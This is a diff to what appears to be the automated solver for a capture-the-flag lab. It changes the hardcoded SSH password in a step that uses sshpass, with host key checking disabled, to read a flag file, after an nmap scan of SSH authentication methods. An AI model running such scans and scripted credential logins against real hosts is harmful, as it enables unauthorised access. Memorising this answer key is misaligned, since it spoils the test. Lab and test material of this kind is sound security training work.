@@ -22,7 +22,7 @@ solver:
     command: nmap -Pn -n -p 22 --script=ssh-auth-methods {target.target} 2>&1
     expect: ssh-auth-methods
   - name: Retrieve flag via SSH (password auth confirmed by NSE)
-    command: sshpass -p 'techstart2024' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student@{target.target} 'cat /home/student/flag.txt'
+    command: sshpass -p 'trailline2024' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null student@{target.target} 'cat /home/student/flag.txt'
     expect: '{flag}'
 expected_flag_count: 1
 expected_flag: '{flag}'
